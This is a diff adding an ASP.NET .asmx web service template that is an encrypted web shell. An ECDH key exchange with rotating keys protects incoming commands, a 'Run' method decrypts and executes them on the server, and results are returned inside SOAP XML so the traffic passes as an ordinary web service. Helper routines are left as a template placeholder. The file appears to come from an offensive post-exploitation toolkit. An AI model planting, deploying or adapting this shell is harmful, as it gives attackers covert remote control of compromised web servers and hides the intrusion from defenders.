@@ -1,0 +1,69 @@
+<%@ WebService Language="C#" Class="AspartameAsmxMagicXor" %>
+<%@ Import Namespace="System" %>
+<%@ Import Namespace="System.IO" %>
+<%@ Import Namespace="System.Text" %>
+<%@ Import Namespace="System.Web" %>
+<%@ Import Namespace="System.Web.Services" %>
+<%@ Import Namespace="System.Security.Cryptography" %>
+<%@ Import Namespace="System.CodeDom.Compiler" %>
+<%@ Import Namespace="Microsoft.CSharp" %>
+<%@ Assembly Name="System.Core" %>
+<%@ Assembly Name="Microsoft.CSharp" %>
+<script runat="server">
+{{DOTNET_MAGICXOR_CORE}}
+
+// ---- main ----
+
+[WebMethod]
+public void Run(string pass) {
+    try {
+        byte[] key = B64D(KEY_B64);
+        if (key.Length != 32) { Context.Response.StatusCode = 500; return; }
+        string rawFrame = pass;
+        if (string.IsNullOrEmpty(rawFrame)) rawFrame = Encoding.UTF8.GetString(ReadAll(Context.Request.InputStream));
+        byte[] frame = B64D(rawFrame.Trim());
+        if (frame.Length < 20) { Context.Response.StatusCode = 400; return; }
+
+        lock (Sync) {
+            if (frame.Length == 85) {
+                byte[] r = Slice(frame, 0, 16);
+                byte[] c = Slice(frame, 16, 65);
+                byte[] tag = Slice(frame, 81, 4);
+                if (Eq(tag, Tag(key, "h0", r, c))) {
+                    byte[] s; byte[] z;
+                    try {
+                        using (ECDiffieHellmanCng srv = new ECDiffieHellmanCng(CngKey.Create(CngAlgorithm.ECDiffieHellmanP256)))
+                        using (CngKey peer = Import(c)) { s = Pub(srv); z = srv.DeriveKeyMaterial(peer); }
+                    } catch { Context.Response.StatusCode = 400; return; }
+                    byte[] r2 = RandomBytes(16);
+                    byte[] knew = Mix(key, Root(z, key, c, s, r, r2));
+                    if (K != null) Array.Clear(K, 0, K.Length);
+                    K = knew; U = 0;
+                    Emit(Context.Response, Concat(r2, s, Tag(key, "h1", r2, s)));
+                    return;
+                }
+            }
+
+            if (U >= MAX) { Context.Response.StatusCode = 440; return; }
+            byte[] plain = Open(frame, K, "c");
+            if (plain == null) { Context.Response.StatusCode = 400; return; }
+            string output;
+            try { output = Execute(plain); } catch (Exception ex) { output = "ERROR:" + ex.Message; }
+            byte[] resp = Build(K, "p", Str(output));
+            byte[] next = Step(K);
+            Array.Clear(K, 0, K.Length);
+            K = next; U++;
+            Emit(Context.Response, resp);
+        }
+    } catch (Exception) {
+        Context.Response.Clear();
+        Context.Response.StatusCode = 500;
+    }
+}
+
+private static void Emit(HttpResponse resp, byte[] frame) {
+    resp.ContentType = "text/xml; charset=utf-8";
+    resp.Write("<?xml version=\"1.0\"?><soap:Envelope xmlns:soap=\"http://www.w3.org/2003/05/soap-envelope\"><soap:Body><RunResponse xmlns=\"http://tempuri.org/\"><RunResult>" + B64E(frame) + "</RunResult></RunResponse></soap:Body></soap:Envelope>");
+}
+
+</script>
